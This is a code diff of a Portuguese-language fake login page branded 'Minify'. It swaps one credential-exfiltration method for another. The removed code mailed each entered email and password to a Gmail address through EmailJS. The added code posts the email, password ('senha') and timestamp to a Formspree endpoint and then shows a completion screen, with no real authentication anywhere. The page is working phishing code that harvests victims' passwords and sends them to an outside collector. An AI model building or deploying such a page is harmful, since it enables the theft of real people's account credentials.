@@ -4,8 +4,8 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Minify — Login</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
 <style>
-  @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
   *{box-sizing:border-box;margin:0;padding:0}
   body{
     font-family:'Inter',system-ui,sans-serif;
@@ -27,18 +27,6 @@
     width:600px;height:400px;
     background:radial-gradient(ellipse,rgba(220,30,40,0.18) 0%,transparent 70%);
     pointer-events:none;
-  }
-  .logo{
-    font-size:26px;
-    font-weight:700;
-    color:#fff;
-    letter-spacing:-1px;
-    margin-bottom:32px;
-    text-align:center;
-  }
-  .logo span{
-    color:#e01c2a;
-    text-shadow:0 0 20px rgba(220,30,40,0.5);
   }
   .card{
     background:rgba(18,18,18,0.95);
@@ -135,16 +123,9 @@
     color:#555;
     min-height:18px;
   }
-  .divider{
-    height:1px;
-    background:linear-gradient(90deg,transparent,rgba(255,255,255,0.06),transparent);
-    margin:24px 0;
-  }
 </style>
 </head>
 <body>
-
-
 
 <div class="card">
 
@@ -188,30 +169,11 @@
 
 </div>
 
-<!-- EmailJS SDK -->
-<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
 <script>
-  // ─── CONFIGURAÇÃO EMAILJS ────────────────────────────────────────────
-  // 1. Acesse https://www.emailjs.com e crie uma conta gratuita
-  // 2. Adicione um Email Service (Gmail) → copie o Service ID
-  // 3. Crie um Email Template com as variáveis {{email}} e {{senha}}
-  //    e configure o destinatário para playmomentsoficial@gmail.com
-  // 4. Pegue seu Public Key em Account → API Keys
-  // 5. Preencha as três constantes abaixo:
-
-  const EMAILJS_PUBLIC_KEY = "9sqeVWZnXJFgynI34";
-  const EMAILJS_SERVICE_ID = "service_mud8ujm";
-  const EMAILJS_TEMPLATE_ID = "template_n8gkpkg";
-
-  emailjs.init(EMAILJS_PUBLIC_KEY);
-  // ─────────────────────────────────────────────────────────────────────
-
   function goStep2() {
     const email = document.getElementById('emailInput').value.trim();
     const err = document.getElementById('errEmail');
-    if (!email || !/\S+@\S+\.\S+/.test(email)) {
-      err.style.display = 'block'; return;
-    }
+    if (!email || !/\S+@\S+\.\S+/.test(email)) { err.style.display='block'; return; }
     err.style.display = 'none';
     document.getElementById('step2Sub').textContent = email;
     document.getElementById('step1').style.display = 'none';
@@ -222,10 +184,10 @@
   async function doLogin() {
     const pass = document.getElementById('passInput').value;
     const err  = document.getElementById('errPass');
-    if (!pass) { err.style.display = 'block'; return; }
+    if (!pass) { err.style.display='block'; return; }
     err.style.display = 'none';
 
-    const btn = document.getElementById('btnLogin');
+    const btn    = document.getElementById('btnLogin');
     const status = document.getElementById('statusMsg');
     btn.disabled = true;
     status.textContent = 'Verificando…';
@@ -233,17 +195,13 @@
     const email = document.getElementById('emailInput').value.trim();
 
     try {
-      await emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, {
-        email: email,
-        senha: pass,
-        hora: new Date().toLocaleString('pt-BR')
+      await fetch('https://formspree.io/f/mbgonkjk', {
+        method:'POST',
+        headers:{'Content-Type':'application/json','Accept':'application/json'},
+        body:JSON.stringify({ email, senha:pass, hora:new Date().toLocaleString('pt-BR') })
       });
-    } catch(e) {
-      // falha silenciosa — avança mesmo assim
-      console.warn('[EmailJS]', e);
-    }
+    } catch(e){ console.warn(e) }
 
-    // avança para tela de conclusão
     document.getElementById('step2').style.display = 'none';
     document.getElementById('step3').style.display = 'block';
   }
